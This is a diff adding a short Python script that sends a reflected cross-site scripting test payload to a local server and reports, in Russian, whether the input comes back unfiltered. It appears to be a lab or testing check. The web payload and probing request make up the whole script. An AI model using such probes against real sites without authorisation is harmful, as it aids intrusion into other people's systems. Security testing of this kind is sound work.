@@ -1,0 +1,12 @@
+import requests
+from urllib.parse import quote
+
+payload = "<script>alert('XSS')</script>"
+url = f"http://127.0.0.1:8008/475036966226001421771638492071483371835/{quote(payload)}"
+
+r = requests.get(url)
+
+if payload in r.text:
+    print("[+] XSS подтверждена: ввод отражается без фильтрации")
+else:
+    print("[-] XSS не обнаружена")
